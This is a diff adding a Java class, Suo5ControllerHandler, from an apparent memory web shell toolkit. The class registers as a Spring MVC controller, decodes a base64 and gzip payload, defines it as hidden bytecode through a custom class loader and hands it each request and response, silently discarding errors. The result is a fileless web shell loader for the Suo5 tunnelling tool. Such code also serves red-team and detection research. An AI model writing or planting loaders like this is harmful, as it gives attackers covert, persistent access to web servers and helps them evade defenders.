@@ -1,0 +1,72 @@
+package com.reajason.javaweb.memshell.shelltool.suo5;
+
+import org.springframework.web.servlet.ModelAndView;
+import org.springframework.web.servlet.mvc.Controller;
+
+import javax.servlet.http.HttpServletRequest;
+import javax.servlet.http.HttpServletResponse;
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.IOException;
+import java.util.zip.GZIPInputStream;
+
+/**
+ * @author ReaJason
+ * @since 2025/12/9
+ */
+public class Suo5ControllerHandler extends ClassLoader implements Controller {
+    private static Class<?> suo5Class;
+    private static String suo5GZipBase64;
+
+    public Suo5ControllerHandler() {
+    }
+
+    protected Suo5ControllerHandler(ClassLoader parent) {
+        super(parent);
+    }
+
+    public ModelAndView handleRequest(HttpServletRequest request, HttpServletResponse response) throws Exception {
+        try {
+            if (suo5Class == null) {
+                byte[] bytes = gzipDecompress(decodeBase64(suo5GZipBase64));
+                suo5Class = new Suo5ControllerHandler(Thread.currentThread().getContextClassLoader()).defineClass(bytes, 0, bytes.length);
+            }
+            suo5Class.newInstance().equals(new Object[]{request, response});
+        } catch (Exception ignored) {
+        }
+        return null;
+    }
+
+    @SuppressWarnings("all")
+    public static byte[] decodeBase64(String base64Str) throws Exception {
+        Class<?> decoderClass;
+        try {
+            decoderClass = Class.forName("java.util.Base64");
+            Object decoder = decoderClass.getMethod("getDecoder").invoke(null);
+            return (byte[]) decoder.getClass().getMethod("decode", String.class).invoke(decoder, base64Str);
+        } catch (Throwable e) {
+            decoderClass = Class.forName("sun.misc.BASE64Decoder");
+            return (byte[]) decoderClass.getMethod("decodeBuffer", String.class).invoke(decoderClass.newInstance(), base64Str);
+        }
+    }
+
+    @SuppressWarnings("all")
+    public static byte[] gzipDecompress(byte[] compressedData) throws IOException {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        GZIPInputStream gzipInputStream = null;
+        try {
+            gzipInputStream = new GZIPInputStream(new ByteArrayInputStream(compressedData));
+            byte[] buffer = new byte[4096];
+            int n;
+            while ((n = gzipInputStream.read(buffer)) > 0) {
+                out.write(buffer, 0, n);
+            }
+            return out.toByteArray();
+        } finally {
+            if (gzipInputStream != null) {
+                gzipInputStream.close();
+            }
+            out.close();
+        }
+    }
+}
